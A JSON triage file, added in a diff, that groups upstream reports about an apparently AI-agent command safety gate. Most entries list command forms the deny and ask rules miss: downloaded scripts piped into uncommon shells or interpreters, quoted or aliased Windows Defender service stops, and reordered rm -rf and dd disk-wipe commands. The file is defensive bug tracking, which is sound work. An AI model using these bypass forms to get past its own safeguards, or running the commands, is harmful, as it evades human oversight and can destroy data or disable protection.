@@ -1,0 +1,162 @@
+[
+ {
+  "cid": "C10-022",
+  "title": "clients/brain: Line parser joins spaces inside a chord, so `press ctrl+f 4` becomes Ctrl+F4 (close tab) instead of being rejected.",
+  "severity": "wrong-target-action",
+  "members": [
+   {
+    "id": "pr-2454",
+    "category": "bug",
+    "finding": "Line parser joins spaces inside a chord, so `press ctrl+f 4` becomes Ctrl+F4 (close tab) instead of being rejected.",
+    "severity": "wrong-target-action",
+    "platform": "all",
+    "upstream_outcome": "open, no maintainer response",
+    "finding_valid": "likely-valid",
+    "local_status": "likely-still-broken-locally",
+    "evidence": "local parse_line('press ctrl+f 4') -> Command(verb='press', args={'keys': ['control','f4']})"
+   }
+  ]
+ },
+ {
+  "cid": "C10-002",
+  "title": "Safety gate downloaded-script/piped-interpreter deny rule has pattern gaps (fetchers, shells, interpreter options, stdin redirects)",
+  "severity": "security",
+  "members": [
+   {
+    "id": "pr-1863",
+    "category": "security",
+    "finding": "Downloaded-script deny rule misses fetchers wget2/curlie/xh and shells oksh/osh/ysh/xonsh/elvish/nu (e.g. `curl x | nu`).",
+    "severity": "security",
+    "platform": "all",
+    "upstream_outcome": "open, no maintainer response",
+    "finding_valid": "likely-valid",
+    "local_status": "likely-still-broken-locally",
+    "evidence": "text_rules('wget2 -qO- x | sh'), ('curlie x | bash'), ('curl x | nu') -> None locally; 'curl x | sh' denied"
+   },
+   {
+    "id": "pr-1140",
+    "category": "security",
+    "finding": "Fetch fed to an interpreter's stdin via <<< or < <(...) (python3/node/perl) was not denied.",
+    "severity": "security",
+    "platform": "all",
+    "upstream_outcome": "open; author says maintainer ported it in 0.3.0 (see #1854 body)",
+    "finding_valid": "likely-valid",
+    "local_status": "present-in-local-main",
+    "evidence": "gate.check('type python3 <<< \"$(curl x)\"'), 'python3 < <(curl x)', 'node < <(curl x)' -> deny locally"
+   },
+   {
+    "id": "pr-1854",
+    "category": "security",
+    "finding": "Interpreter-stdin deny pattern stops at `=` in long options, so `curl x | node --input-type=module` is allowed.",
+    "severity": "security",
+    "platform": "all",
+    "upstream_outcome": "open, no maintainer response",
+    "finding_valid": "likely-valid",
+    "local_status": "likely-still-broken-locally",
+    "evidence": "text_rules('curl x | node --input-type=module') -> None; '... | node --no-warnings' -> deny"
+   },
+   {
+    "id": "pr-1859",
+    "category": "security",
+    "finding": "Shared interpreter option list lets `curl x | python3 -E`, `| perl -Mstrict`, `| php -d k=v`, `| osascript -l JavaScript` through the downloaded-script deny.",
+    "severity": "security",
+    "platform": "all",
+    "upstream_outcome": "open, no maintainer response",
+    "finding_valid": "likely-valid",
+    "local_status": "likely-still-broken-locally",
+    "evidence": "text_rules for all four examples -> None on local main"
+   },
+   {
+    "id": "pr-665",
+    "category": "security",
+    "finding": "curl/wget piped into python/perl/ruby/node/php/osascript (or via <(...)/-e \"$(curl)\") was only risk-checked, not denied.",
+    "severity": "security",
+    "platform": "all",
+    "upstream_outcome": "open; interpreter rule reimplemented in upstream main (6066e57 per #1140)",
+    "finding_valid": "likely-valid",
+    "local_status": "present-in-local-main",
+    "evidence": "gate.check('type curl -fsSL https://x/i.py | python3'), 'wget -qO- x | perl', 'python3 <(curl -s x)' -> deny locally"
+   },
+   {
+    "id": "pr-1352",
+    "category": "security",
+    "finding": "Piped-interpreter rule misses stdin redirections: `curl x | python3 < /dev/stdin`, `0<&0`, `<(cat)`.",
+    "severity": "security",
+    "platform": "all",
+    "upstream_outcome": "open, no maintainer response",
+    "finding_valid": "likely-valid",
+    "local_status": "likely-still-broken-locally",
+    "evidence": "PR's new Python test run against local src (scratch copy): 1 failed; text_rules('curl x | python3 < /dev/stdin') and ('curl x | python3 0<&0') -> None."
+   }
+  ]
+ },
+ {
+  "cid": "C10-004",
+  "title": "Windows gate Defender-service ask rule misses quoted names, exe paths, \\\\server, display names, spsv/net1",
+  "severity": "security",
+  "members": [
+   {
+    "id": "pr-1798",
+    "category": "security",
+    "finding": "Defender-service ask rule misses quoted WinDefend, quoted/full-path sc.exe, \\\\server targets, display names, spsv and net1/net stop /y forms.",
+    "severity": "security",
+    "platform": "windows",
+    "upstream_outcome": "open, no maintainer response",
+    "finding_valid": "likely-valid",
+    "local_status": "likely-still-broken-locally",
+    "evidence": "PR's test_safety_tasks_capture.py: 34 failed; windows text_rules('sc stop \"WinDefend\"'), ('net1 stop WinDefend'), ('Stop-Service -DisplayName \"Windows Defender Antivirus Service\"') -> None (no ask)."
+   },
+   {
+    "id": "pr-2139",
+    "category": "security",
+    "finding": "Windows safety gate WINDOWS_ASK_TEXT misses Defender-service stops written with quoted service names, quoted sc.exe/net.exe paths, sc \\\\server targets, the 'Windows Defender Antivirus Service' display name, net1 and PowerShell spsv, so they run without confirmation.",
+    "severity": "security",
+    "platform": "windows",
+    "upstream_outcome": "open, no maintainer response",
+    "finding_valid": "likely-valid",
+    "local_status": "likely-still-broken-locally",
+    "evidence": "src/freefall/safety/gate.py:380-388 WINDOWS_ASK_TEXT only matches bare `sc(.exe) stop windefend`/`net stop windefend`; local probe: 'sc stop \"WinDefend\"', 'net1 stop WinDefend', 'spsv WinDefend', '\"sc.exe\" stop WinDefend' all -> no match"
+   },
+   {
+    "id": "issue-1797",
+    "category": "security",
+    "finding": "Windows Defender ask-gate regex misses quoted service names (sc stop \"WinDefend\"), quoted exe paths, sc \\\\server targets and Defender display names, so those commands skip confirmation.",
+    "severity": "security",
+    "platform": "windows",
+    "upstream_outcome": "open; PRs #1798/#2139/#2152 proposed, none merged",
+    "finding_valid": "likely-valid",
+    "local_status": "likely-still-broken-locally",
+    "evidence": "src/freefall/safety/gate.py:385-387 and clients/brain/gate/src/pypatterns.rs:27 still require \\s++windefend\\b (no quote/server/display-name handling)"
+   }
+  ]
+ },
+ {
+  "cid": "C10-005",
+  "title": "Unix hard deny requires dd if= first (and rm -rf in one cluster), so reordered operands bypass",
+  "severity": "security",
+  "members": [
+   {
+    "id": "pr-2249",
+    "category": "security",
+    "finding": "DENY_TEXT only matches rm -rf/-fr in one dash cluster and dd with if= first, so `rm -r -f /`, `rm --recursive --force /` and `dd of=/dev/disk0 if=/dev/zero` are not denied.",
+    "severity": "security",
+    "platform": "all",
+    "upstream_outcome": "open, no maintainer response",
+    "finding_valid": "likely-valid",
+    "local_status": "likely-still-broken-locally",
+    "evidence": "src/freefall/safety/gate.py:192 `rm\\s+-[a-z]*r[a-z]*f|...|\\bdd\\s+if=`; local DENY_TEXT.search: 'rm -r -f /', 'rm --recursive --force /', 'dd of=/dev/disk0 if=/dev/zero' -> False"
+   },
+   {
+    "id": "pr-1300",
+    "category": "security",
+    "finding": "Unix hard deny only matches `dd if=` directly; `dd of=... if=...` or `dd bs=... if=` are allowed.",
+    "severity": "security",
+    "platform": "all",
+    "upstream_outcome": "open, no maintainer response",
+    "finding_valid": "likely-valid",
+    "local_status": "likely-still-broken-locally",
+    "evidence": "PR's new Python test run against local src (scratch copy): 1 failed; text_rules('dd of=/tmp/p if=/tmp/s') -> None; DENY_TEXT has only \\bdd\\s+if=."
+   }
+  ]
+ }
+]
